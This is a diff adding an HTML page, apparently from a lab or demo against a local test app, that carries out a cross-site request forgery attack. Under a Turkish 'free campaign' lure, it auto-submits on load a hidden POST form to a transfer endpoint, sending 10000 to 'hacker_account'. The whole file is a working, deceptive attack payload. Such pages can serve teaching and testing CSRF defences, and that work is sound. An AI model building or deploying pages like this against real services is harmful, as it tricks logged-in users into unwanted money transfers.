@@ -1,0 +1,11 @@
+<!DOCTYPE html>
+<html>
+<body onload="document.forms[0].submit()">
+    <h1>Senin için bedava kampanya!</h1>
+    <form action="http://localhost:3002/transfer" method="POST">
+        <input type="hidden" name="amount" value="10000" />
+        <input type="hidden" name="to" value="hacker_account" />
+        <input type="submit" value="Tıkla ve Kazan!" />
+    </form>
+</body>
+</html>
